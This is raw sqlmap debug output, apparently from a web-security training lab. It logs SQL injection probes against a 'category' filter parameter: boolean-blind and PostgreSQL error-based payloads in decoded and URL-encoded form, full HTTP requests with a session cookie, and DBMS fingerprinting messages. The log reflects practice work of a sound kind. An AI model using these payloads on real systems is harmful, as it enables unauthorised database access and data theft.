+GET /filter?category=Gifts%27%20AND%208928%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20CODE%28NULL%29%29%20IS%20NULL%29%20THEN%208928%20ELSE%20%28SELECT%204226%20UNION%20SELECT%205824%29%20END%29%29--%20oOMv HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:10] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:10] [PAYLOAD] Gifts' AND 3384=(SELECT (CASE WHEN ((SELECT PARSENAME(NULL,NULL)) IS NULL) THEN 3384 ELSE (SELECT 8367 UNION SELECT 1844) END))-- MjsN
+[13:18:10] [TRAFFIC OUT] HTTP request [#72]:
+GET /filter?category=Gifts%27%20AND%203384%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20PARSENAME%28NULL%2CNULL%29%29%20IS%20NULL%29%20THEN%203384%20ELSE%20%28SELECT%208367%20UNION%20SELECT%201844%29%20END%29%29--%20MjsN HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:11] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:11] [PAYLOAD] Gifts' AND 8272=(SELECT (CASE WHEN ((SELECT IFNULL(QUARTER(NULL),NULL XOR NULL)) IS NULL) THEN 8272 ELSE (SELECT 6819 UNION SELECT 5683) END))-- -
+[13:18:11] [TRAFFIC OUT] HTTP request [#73]:
+GET /filter?category=Gifts%27%20AND%208272%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20IFNULL%28QUARTER%28NULL%29%2CNULL%20XOR%20NULL%29%29%20IS%20NULL%29%20THEN%208272%20ELSE%20%28SELECT%206819%20UNION%20SELECT%205683%29%20END%29%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:12] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:12] [PAYLOAD] Gifts' AND 3652=(SELECT (CASE WHEN ((SELECT INSTR2(NULL,NULL) FROM DUAL) IS NULL) THEN 3652 ELSE (SELECT 6196 UNION SELECT 1315) END))-- pVog
+[13:18:12] [TRAFFIC OUT] HTTP request [#74]:
+GET /filter?category=Gifts%27%20AND%203652%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20INSTR2%28NULL%2CNULL%29%20FROM%20DUAL%29%20IS%20NULL%29%20THEN%203652%20ELSE%20%28SELECT%206196%20UNION%20SELECT%201315%29%20END%29%29--%20pVog HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:12] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:12] [PAYLOAD] Gifts' AND 7232=(SELECT (CASE WHEN ((SELECT QUOTE_IDENT(NULL)) IS NULL) THEN 7232 ELSE (SELECT 4745 UNION SELECT 4036) END))-- ulYf
+[13:18:12] [TRAFFIC OUT] HTTP request [#75]:
+GET /filter?category=Gifts%27%20AND%207232%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20QUOTE_IDENT%28NULL%29%29%20IS%20NULL%29%20THEN%207232%20ELSE%20%28SELECT%204745%20UNION%20SELECT%204036%29%20END%29%29--%20ulYf HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:13] [PAYLOAD] Gifts' AND 6888=(SELECT (CASE WHEN ((SELECT (CHR(83)||CHR(71)||CHR(105)||CHR(69)))='ajkW') THEN 6888 ELSE (SELECT 7021 UNION SELECT 2286) END))-- VfHq
+[13:18:13] [TRAFFIC OUT] HTTP request [#76]:
+GET /filter?category=Gifts%27%20AND%206888%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20%28CHR%2883%29%7C%7CCHR%2871%29%7C%7CCHR%28105%29%7C%7CCHR%2869%29%29%29%3D%27ajkW%27%29%20THEN%206888%20ELSE%20%28SELECT%207021%20UNION%20SELECT%202286%29%20END%29%29--%20VfHq HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:14] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:14] [INFO] heuristic (extended) test shows that the back-end DBMS could be 'PostgreSQL' 
+it looks like the back-end DBMS is 'PostgreSQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+[13:18:14] [DEBUG] used the default behavior, running in batch mode
+for the remaining tests, do you want to include all tests for 'PostgreSQL' extending provided level (3) and risk (2) values? [Y/n] Y
+[13:18:14] [DEBUG] used the default behavior, running in batch mode
+[13:18:14] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (subquery - comment)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (comment)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (comment)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT - comment)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (MySQL comment)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (MySQL comment)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (Microsoft Access comment)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (Microsoft Access comment)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL RLIKE boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (ELT)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (ELT)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'PostgreSQL AND boolean-based blind - WHERE or HAVING clause (CAST)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'PostgreSQL OR boolean-based blind - WHERE or HAVING clause (CAST)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Oracle AND boolean-based blind - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Oracle OR boolean-based blind - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'SQLite AND boolean-based blind - WHERE or HAVING clause (JSON)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'SQLite OR boolean-based blind - WHERE or HAVING clause (JSON)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (MAKE_SET - original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (ELT)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (ELT - original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (bool*int)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (bool*int - original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (GENERATE_SERIES)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (GENERATE_SERIES - original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Oracle boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Oracle boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Informix boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Informix boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Microsoft Access boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Microsoft Access boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (DUAL)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (DUAL - original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (CASE)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (CASE - original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY clause (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY clause (GENERATE_SERIES)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - ORDER BY clause' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - ORDER BY clause (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Oracle boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Oracle boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Microsoft Access boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Microsoft Access boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'SAP MaxDB boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'SAP MaxDB boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'IBM DB2 boolean-based blind - ORDER BY clause' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'IBM DB2 boolean-based blind - ORDER BY clause (original value)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'HAVING boolean-based blind - WHERE, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Stacked queries (GENERATE_SERIES)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Stacked queries (IF)' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Oracle boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'Microsoft Access boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'SAP MaxDB boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.6 OR error-based - WHERE or HAVING clause (GTID_SUBSET)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 8.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UUID_TO_BIN)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 8.0 OR error-based - WHERE or HAVING clause (UUID_TO_BIN)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (BIGINT UNSIGNED)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (BIGINT UNSIGNED)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXP)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (EXP)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.7.8 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON_KEYS)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.7.8 OR error-based - WHERE or HAVING clause (JSON_KEYS)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.0 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.0 (inline) error-based - Table name clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 4.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL >= 4.1 OR error-based - WHERE or HAVING clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [DEBUG] skipping test 'MySQL OR error-based - WHERE or HAVING clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:14] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[13:18:14] [PAYLOAD] Gifts' AND 2632=CAST((CHR(113)||CHR(118)||CHR(112)||CHR(106)||CHR(113))||(SELECT (CASE WHEN (2632=2632) THEN 1 ELSE 0 END))::text||(CHR(113)||CHR(112)||CHR(118)||CHR(106)||CHR(113)) AS NUMERIC)-- XeRo
+[13:18:14] [TRAFFIC OUT] HTTP request [#77]:
+GET /filter?category=Gifts%27%20AND%202632%3DCAST%28%28CHR%28113%29%7C%7CCHR%28118%29%7C%7CCHR%28112%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%282632%3D2632%29%20THEN%201%20ELSE%200%20END%29%29%3A%3Atext%7C%7C%28CHR%28113%29%7C%7CCHR%28112%29%7C%7CCHR%28118%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%20AS%20NUMERIC%29--%20XeRo HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:15] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:15] [INFO] testing 'PostgreSQL OR error-based - WHERE or HAVING clause'
+[13:18:15] [PAYLOAD] -1152
+[13:18:15] [TRAFFIC OUT] HTTP request [#78]:
+GET /filter?category=-1152 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:16] [PAYLOAD] -4104' OR 2229=CAST((CHR(113)||CHR(118)||CHR(112)||CHR(106)||CHR(113))||(SELECT (CASE WHEN (2229=2229) THEN 1 ELSE 0 END))::text||(CHR(113)||CHR(112)||CHR(118)||CHR(106)||CHR(113)) AS NUMERIC)-- XOwa
+[13:18:16] [TRAFFIC OUT] HTTP request [#79]:
+GET /filter?category=-4104%27%20OR%202229%3DCAST%28%28CHR%28113%29%7C%7CCHR%28118%29%7C%7CCHR%28112%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%282229%3D2229%29%20THEN%201%20ELSE%200%20END%29%29%3A%3Atext%7C%7C%28CHR%28113%29%7C%7CCHR%28112%29%7C%7CCHR%28118%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%20AS%20NUMERIC%29--%20XOwa HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:17] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR error-based - WHERE or HAVING clause (IN)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONVERT)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR error-based - WHERE or HAVING clause (CONVERT)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONCAT)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR error-based - WHERE or HAVING clause (CONCAT)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (XMLType)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (XMLType)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (UTL_INADDR.GET_HOST_ADDRESS)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (UTL_INADDR.GET_HOST_ADDRESS)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (DBMS_UTILITY.SQLID_TO_SQLHASH)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (DBMS_UTILITY.SQLID_TO_SQLHASH)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Firebird AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Firebird OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'MonetDB AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'MonetDB OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Vertica AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Vertica OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'InterSystems Cache AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'InterSystems Cache OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'CUBRID AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'CUBRID OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Virtuoso AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Virtuoso OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'IBM DB2 AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'IBM DB2 OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'ClickHouse AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'ClickHouse OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'ClickHouse AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (getSetting)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'H2 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (CAST)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'H2 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (CAST)' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Spanner AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
+[13:18:17] [DEBUG] skipping test 'Spanner OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause' because the heuristic tests showed that the back-end DBMS could be 'PostgreSQL'
